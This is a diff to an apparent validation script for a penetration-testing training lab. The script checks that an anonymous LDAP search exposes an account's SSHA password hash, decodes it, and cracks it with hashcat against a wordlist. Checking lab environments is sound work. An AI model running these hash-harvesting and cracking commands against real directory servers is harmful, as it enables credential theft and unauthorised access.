@@ -187,12 +187,16 @@ grep -Fq 'objectClass: inetOrgPerson' <<<"$ldap_people"
 echo "PASS LDAP: subtree filter and objectClass enumeration"
 
 ldap_hash_output="$(ldapsearch -LLL -o ldif-wrap=no -x -H "ldap://$HOST" -b 'uid=archive,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' uid userPassword)"
-if ! grep -Fq 'userPassword: {SSHA}' <<<"$ldap_hash_output"; then
+ldap_hash_b64="$(sed -n 's/^userPassword:: //p' <<<"$ldap_hash_output")"
+if [ -n "$ldap_hash_b64" ]; then
+  printf '%s' "$ldap_hash_b64" | base64 -d > "$tmp/ldap-archive.ssha"
+else
+  sed -n 's/^userPassword: //p' <<<"$ldap_hash_output" > "$tmp/ldap-archive.ssha"
+fi
+if ! grep -Fq '{SSHA}' "$tmp/ldap-archive.ssha"; then
   printf 'LDAP anonymous search did not expose the expected SSHA value. Response:\n%s\n' "$ldap_hash_output" >&2
   exit 1
 fi
-ldap_hash="$(sed -n 's/^userPassword: //p' <<<"$ldap_hash_output")"
-printf '%s\n' "$ldap_hash" > "$tmp/ldap-archive.ssha"
 hashcat -m 111 -a 0 "$tmp/ldap-archive.ssha" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/ldap-hashcat.pot" --outfile="$tmp/ldap-hashcat-cracked.txt" --quiet >"$tmp/ldap-hashcat.log" 2>&1 || true
 if ! grep -Fq 'password' "$tmp/ldap-hashcat-cracked.txt" 2>/dev/null; then
   printf 'Hashcat did not recover the LDAP SSHA password. Output:\n%s\n' "$(cat "$tmp/ldap-hashcat.log")" >&2
